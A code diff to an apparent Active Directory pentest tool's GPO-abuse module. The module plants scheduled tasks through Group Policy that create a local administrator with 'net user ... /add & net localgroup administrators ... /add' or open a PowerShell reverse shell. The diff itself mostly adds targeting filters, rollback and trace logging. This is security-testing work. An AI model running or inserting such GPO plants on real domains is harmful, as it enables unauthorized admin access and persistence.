@@ -29,7 +29,8 @@ Vendor verification (read before writing):
 
 from __future__ import annotations
 
-from dataclasses import dataclass
+import re
+from dataclasses import dataclass, field
 from typing import Any, Awaitable, Callable, Optional
 
 from adscan_internal import (
@@ -46,7 +47,10 @@ from adscan_internal.services.gpo_immediate_task_xml import (
     bump_gpt_ini_version,
     build_immediate_task_xml,
     compute_next_machine_version,
+    gpt_ini_version,
     merge_machine_extension_names,
+    plant_trace_line,
+    revert_trace_line,
 )
 from adscan_internal.services.ldap_transport_service import (
     ADscanLDAPConfig,
@@ -61,6 +65,7 @@ from adscan_internal.services.smb_transport import (
     smb_machine_with_fallback,
     upload_unc_file_bytes,
 )
+from adscan_internal.services.windows_account_commands import net_user_add_command
 from adscan_internal.services.cleanup_verification import (
     VERIFY_FILE_CONTENT,
     VERIFY_GPO_VERSION,
@@ -82,7 +87,7 @@ class GPOPayload:
 
     * ``"add_local_admin"`` — params: ``{"username": str, "password": str}``.
       Translates to ``net localgroup administrators <user> /add`` (after a
-      best-effort ``net user <user> <password> /add``).
+      best-effort ``net user <user> <password> /add /y``).
     * ``"reverse_shell_ps_b64"`` — params: ``{"ip": str, "port": int}``.
       Translates to a base64-encoded PowerShell TCP reverse shell.
     * ``"raw_command"`` — params: ``{"command": str}``. Whatever the operator
@@ -114,8 +119,11 @@ def _payload_to_command(payload: GPOPayload) -> tuple[str, bool]:
             raise ValueError(
                 "add_local_admin payload requires 'username' and 'password'"
             )
+        # The creation command comes from the one builder: it carries the
+        # switch that answers the long-password question, without which the
+        # task waits for a keystroke on the target and creates nothing.
         compound = (
-            f"net user {user} {pwd} /add & net localgroup administrators {user} /add"
+            f"{net_user_add_command(user, pwd)} & net localgroup administrators {user} /add"
         )
         # NOTE: unlike the MSSQL SeImpersonate / HasSession attack steps, this
         # command does NOT run synchronously under ADscan's control — it only
@@ -164,6 +172,16 @@ class GPOImmediateTaskResult:
     change_ids: tuple[str, ...]
     rolled_back: bool = False
     error: str | None = None
+    #: With ``auto_rollback=False`` the plant persists on purpose (the target must
+    #: apply it), so the caller owns its revert: this runs the undo stack in
+    #: reverse through the shared revert precedence (cleanup account, privileged
+    #: credential, the author's GPO write right) and returns True only when every
+    #: step confirmed. ``None`` when there is nothing left to undo. The final
+    #: revert pass has no reverter for the GPO change kinds, so a caller that
+    #: drops this leaves the planted item on the GPO.
+    undo: Optional[Callable[[], Awaitable[bool]]] = field(
+        default=None, repr=False, compare=False
+    )
 
 
 # ---------------------------------------------------------------------------
@@ -248,6 +266,8 @@ class GPOExploitationMixin:
         gpo_display_name: str,
         gpc_path: str,
         payload: GPOPayload,
+        filter_computer: str,
+        filter_computer_type: str = "NETBIOS",
         task_name: str | None = None,
         principal_dn_for_guard: str | None = None,
         auto_rollback: bool = True,
@@ -323,6 +343,8 @@ class GPOExploitationMixin:
             name=effective_task_name,
             command=command_str,
             powershell=use_powershell,
+            filter_computer=filter_computer,
+            filter_computer_type=filter_computer_type,
         ).encode("utf-8")
 
         sysvol_root = gpc_path.rstrip("\\")
@@ -536,6 +558,26 @@ class GPOExploitationMixin:
                 )
             )
 
+            # Decision log: what the plant wrote, so a computer that does not
+            # apply it is diagnosed from the trace (never the command: it
+            # carries the created account's password).
+            print_info_debug(
+                plant_trace_line(
+                    gpo_id=_gpo_guid(gpo_dn),
+                    gpt_ini_before=gpt_ini_version(original_gpt_ini),
+                    gpt_ini_after=gpt_ini_version(new_gpt_ini),
+                    ldap_version_before=current_version,
+                    ldap_version_after=new_version,
+                    extensions_before=current_extensions,
+                    extensions_after=new_extensions,
+                    xml_path=sched_xml_unc,
+                    xml_bytes=len(xml_bytes),
+                    task_name=effective_task_name,
+                    filter_computer=filter_computer,
+                    filter_computer_type=filter_computer_type,
+                )
+            )
+
             print_success(
                 f"GPO immediate-task planted on {masked_target} "
                 f"(task={effective_task_name})"
@@ -551,12 +593,18 @@ class GPOExploitationMixin:
                     rolled_back=True,
                 )
 
+            planted_undo = list(undo_stack)
+
+            async def _undo_plant() -> bool:
+                return await _rollback(planted_undo, ledger)
+
             return GPOImmediateTaskResult(
                 success=True,
                 gpo_dn=gpo_dn,
                 task_name=effective_task_name,
                 change_ids=tuple(change_ids),
                 rolled_back=False,
+                undo=_undo_plant,
             )
 
         except Exception as exc:  # noqa: BLE001
@@ -583,6 +631,15 @@ class GPOExploitationMixin:
 # ---------------------------------------------------------------------------
 # Internal: undo factories + rollback driver
 # ---------------------------------------------------------------------------
+
+
+_GPO_GUID_RE = re.compile(r"\{[0-9A-Fa-f-]{36}\}")
+
+
+def _gpo_guid(text: str) -> str:
+    """The GPO's GUID from its DN or its SYSVOL path (the text itself when absent)."""
+    match = _GPO_GUID_RE.search(str(text or ""))
+    return match.group(0) if match else str(text or "")
 
 
 def _b64(data: bytes) -> str:
@@ -747,9 +804,24 @@ def _make_gptini_undo(
 
         async def _run() -> tuple[bool, Optional[str]]:
             async with smb_machine_with_fallback(reverter.smb_config(candidate)) as machine:
+                try:
+                    planted = bytes(await read_unc_file_bytes(machine, unc))
+                except Exception:  # noqa: BLE001 - the before-value is for the log only
+                    planted = b""
                 await upload_unc_file_bytes(machine, unc, original_bytes)
                 current = await read_unc_file_bytes(machine, unc)
-            if bytes(current) == bytes(original_bytes):
+            confirmed = bytes(current) == bytes(original_bytes)
+            print_info_debug(
+                revert_trace_line(
+                    what="gpt_ini",
+                    gpo_id=_gpo_guid(unc),
+                    before=gpt_ini_version(planted),
+                    after=gpt_ini_version(bytes(current)),
+                    expected=gpt_ini_version(original_bytes),
+                    confirmed=confirmed,
+                )
+            )
+            if confirmed:
                 return True, None
             return False, "the re-read gpt.ini differs from the original"
 
@@ -785,6 +857,12 @@ def _make_ldap_undo(
         config = reverter.ldap_config(candidate)
 
         async def _run() -> tuple[bool, Optional[str]]:
+            try:
+                planted_version, planted_extensions = await _ldap_read_versions(
+                    ldap_config=config, gpo_dn=gpo_dn
+                )
+            except Exception:  # noqa: BLE001 - the before-values are for the log only
+                planted_version, planted_extensions = None, None
             await _ldap_modify_versions(
                 ldap_config=config,
                 gpo_dn=gpo_dn,
@@ -794,11 +872,24 @@ def _make_ldap_undo(
             version, extensions = await _ldap_read_versions(
                 ldap_config=config, gpo_dn=gpo_dn
             )
+            failure: Optional[str] = None
             if version != old_version:
-                return False, f"versionNumber reads {version}, expected {old_version}"
-            if old_extensions is not None and (extensions or "") != old_extensions:
-                return False, "gPCMachineExtensionNames does not match the original"
-            return True, None
+                failure = f"versionNumber reads {version}, expected {old_version}"
+            elif old_extensions is not None and (extensions or "") != old_extensions:
+                failure = "gPCMachineExtensionNames does not match the original"
+            print_info_debug(
+                revert_trace_line(
+                    what="ldap",
+                    gpo_id=_gpo_guid(gpo_dn),
+                    before=planted_version,
+                    after=version,
+                    expected=old_version,
+                    confirmed=failure is None,
+                    extensions_before=planted_extensions,
+                    extensions_after=extensions,
+                )
+            )
+            return failure is None, failure
 
         return run_async_sync(_run())
 
@@ -897,14 +988,17 @@ async def _ldap_modify_versions(
 async def _rollback(
     undo_stack: list[tuple[str, Callable[[], Awaitable[None]]]],
     ledger: Any,
-) -> None:
+) -> bool:
     """Execute ``undo_stack`` in reverse order, swallowing per-step failures.
 
-    Each step is responsible for marking its own ledger entry; we swallow the
-    raised exception here so subsequent steps still run (best-effort).
+    Each step is responsible for marking its own ledger entry (a step that no
+    candidate could confirm raises after settling ``manual_required``); we swallow
+    the raised exception here so subsequent steps still run (best-effort).
+    Returns True only when every step completed without raising.
     """
     if not undo_stack:
-        return
+        return True
+    all_ok = True
     print_info_verbose(
         f"Rolling back {len(undo_stack)} GPO mutation(s) in reverse order"
     )
@@ -913,6 +1007,8 @@ async def _rollback(
         try:
             await undo()
         except Exception as exc:  # noqa: BLE001
+            all_ok = False
             telemetry.capture_exception(exc)
             print_exception(exception=exc)
             print_warning(f"Rollback step failed (continuing): {description}: {exc}")
+    return all_ok
